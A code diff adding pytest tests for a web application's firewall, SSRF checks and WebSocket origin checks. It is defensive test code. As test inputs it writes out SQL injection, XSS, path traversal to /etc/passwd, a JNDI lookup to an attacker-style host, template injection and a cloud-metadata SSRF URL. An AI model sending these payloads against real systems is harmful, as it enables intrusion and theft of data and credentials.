@@ -4,9 +4,11 @@ Rate Limiting, and HTTP Security Headers.
 """
 
 import os
+import socket
 import sys
 import time
 from pathlib import Path
+from unittest.mock import MagicMock, patch
 
 import pytest
 from fastapi.testclient import TestClient
@@ -17,7 +19,7 @@ import main
 from auth import create_session, hash_password
 from db import clean_snapshot, connect, now, parse_snapshot
 from security import (
-     create_ws_ticket,
+    create_ws_ticket,
     is_safe_public_hostname,
     rate_limiter,
     resolve_safe_upload_path,
@@ -27,7 +29,9 @@ from security import (
     validate_room_code,
     validate_safe_external_url,
     validate_slug,
+    verify_hostname_not_private_ip,
     verify_ws_ticket,
+    waf_engine,
 )
 
 
@@ -276,3 +280,150 @@ class TestRateLimitingAndSecurityHeaders:
         finally:
             rate_limiter.enabled_in_tests = False
             rate_limiter.clear()
+
+
+class TestWAFAndAdvancedSecurity:
+    """Verify two-layer WAF rules, auto-ban, DNS SSRF checks, redirect hop checks, and CSWSH origin checks."""
+
+    def setup_method(self):
+        waf_engine.clear()
+        waf_engine.enabled_in_tests = True
+
+    def teardown_method(self):
+        waf_engine.enabled_in_tests = False
+        waf_engine.clear()
+
+    def test_waf_blocks_sqli_in_query_and_body(self):
+        res_q = client.get("/search", params={"q": "1' UNION SELECT 1,2,3--"})
+        assert res_q.status_code == 403
+        assert res_q.headers.get("X-WAF-Block") == "sqli"
+
+        res_b = client.post("/auth/register", json={"name": "admin' OR 1=1--", "password": "Password123"})
+        assert res_b.status_code == 403
+        assert res_b.headers.get("X-WAF-Block") == "sqli"
+
+    def test_waf_blocks_xss_in_query_and_body(self):
+        res_q = client.get("/search", params={"q": "<script>alert(1)</script>"})
+        assert res_q.status_code == 403
+        assert res_q.headers.get("X-WAF-Block") == "xss"
+
+        res_b = client.post(
+            "/party/create",
+            json={
+                "media": {"slug": "550-movie", "tmdbId": 550, "type": "movie"},
+                "guestName": "<img src=x onerror=alert(1)>",
+            },
+        )
+        assert res_b.status_code == 403
+        assert res_b.headers.get("X-WAF-Block") == "xss"
+
+    def test_waf_blocks_double_encoded_traversal_and_lfi(self):
+        res = client.get("/search?q=%252e%252e%252fetc%252fpasswd")
+        assert res.status_code == 403
+        assert res.headers.get("X-WAF-Block") == "path-traversal"
+
+    def test_waf_blocks_cmdi_ssti_and_jndi(self):
+        res_jndi = client.get("/search", params={"q": "${jndi:ldap://evil.example/a}"})
+        assert res_jndi.status_code == 403
+        assert res_jndi.headers.get("X-WAF-Block") == "cmdi-ssti"
+
+        res_ssti = client.get("/search", params={"q": "{{7*7}}"})
+        assert res_ssti.status_code == 403
+        assert res_ssti.headers.get("X-WAF-Block") == "cmdi-ssti"
+
+    def test_waf_blocks_recon_paths_and_scanners(self):
+        for recon_path in ["/.env", "/.git/config", "/wp-login.php", "/phpmyadmin"]:
+            res = client.get(recon_path)
+            assert res.status_code == 403
+            assert res.headers.get("X-WAF-Block") == "recon-path"
+
+        waf_engine.clear()
+        for ua in ["sqlmap/1.7", "Mozilla/5.0 Nikto/2.1.6"]:
+            res_ua = client.get("/health", headers={"User-Agent": ua})
+            assert res_ua.status_code == 403
+            assert res_ua.headers.get("X-WAF-Block") == "bad-user-agent"
+
+    def test_waf_rejects_disallowed_method_and_oversized_payload(self):
+        res_method = client.request("TRACE", "/health")
+        assert res_method.status_code == 405
+        assert res_method.headers.get("X-WAF-Block") == "invalid-method"
+
+        oversized = "a" * (300 * 1024)
+        res_big = client.post("/auth/register", json={"name": oversized, "password": "Password123"})
+        assert res_big.status_code == 413
+        assert res_big.headers.get("X-WAF-Block") == "payload-too-large"
+
+    def test_waf_auto_bans_repeat_offenders(self):
+        for _ in range(5):
+            res = client.get("/.env")
+            assert res.status_code == 403
+        # Subsequent clean request must be blocked with ip-banned + Retry-After
+        res_clean = client.get("/health")
+        assert res_clean.status_code == 403
+        assert res_clean.headers.get("X-WAF-Block") == "ip-banned"
+        assert "Retry-After" in res_clean.headers
+
+    def test_waf_allows_legitimate_titles_without_false_positives(self):
+        assert client.get("/health").status_code == 200
+        for legitimate_title in [
+            "L'amore ai tempi del colera",
+            "O'Brien",
+            "Mission: Impossible",
+            "Mr. & Mrs. Smith",
+            "100% Wolf",
+        ]:
+            res = client.post(
+                "/party/create",
+                json={
+                    "media": {
+                        "slug": "550-movie-test",
+                        "tmdbId": 550,
+                        "type": "movie",
+                        "titleName": legitimate_title,
+                    },
+                    "guestName": "Mario O'Connor",
+                },
+            )
+            assert res.status_code == 200, f"False positive on {legitimate_title!r}"
+
+    def test_dns_ssrf_check_blocks_private_and_metadata_ips(self):
+        with patch("security.socket.getaddrinfo", return_value=[(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("127.0.0.1", 0))]):
+            assert verify_hostname_not_private_ip("127.0.0.1.nip.io") is False
+        with patch("security.socket.getaddrinfo", return_value=[(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("169.254.169.254", 0))]):
+            assert verify_hostname_not_private_ip("metadata-alias.example.com") is False
+        with patch("security.socket.getaddrinfo", return_value=[(socket.AF_INET, socket.SOCK_STREAM, 6, "", ("93.184.216.34", 0))]):
+            assert verify_hostname_not_private_ip("example.com") is True
+
+    def test_vixsrc_redirect_blocks_hop_by_hop_ssrf(self):
+        orig = main.VIXSRC_DOMAIN
+        try:
+            main.VIXSRC_DOMAIN = "vixsrc.to"
+            hop1 = MagicMock()
+            hop1.status_code = 302
+            hop1.headers = {"location": "http://169.254.169.254/latest/meta-data/"}
+            hop1.url = "https://vixsrc.to"
+            with patch("main.requests.get", return_value=hop1) as mock_get:
+                res = main.check_vixsrc_redirect(force=True)
+            assert mock_get.call_count == 1
+            assert res["redirected"] is False
+            assert "untrusted or blocked" in (res.get("error") or "")
+        finally:
+            main.VIXSRC_DOMAIN = orig
+
+    def test_websocket_blocks_disallowed_origin_when_cors_restricted(self):
+        uid, session_token = _ensure_test_user("WsOriginHost")
+        create_res = client.post(
+            "/party/create",
+            json={"media": {"slug": "550-movie", "tmdbId": 550, "type": "movie"}},
+            headers={"Authorization": f"Bearer {session_token}"},
+        )
+        code = create_res.json()["code"]
+        ticket = create_ws_ticket(uid)
+
+        with patch.dict("os.environ", {"SC_CORS_ORIGINS": "https://app.example.com"}):
+            with pytest.raises(Exception):
+                with client.websocket_connect(
+                    f"/ws/party/{code}?token={ticket}",
+                    headers={"Origin": "https://evil.attacker.example"},
+                ):
+                    pass
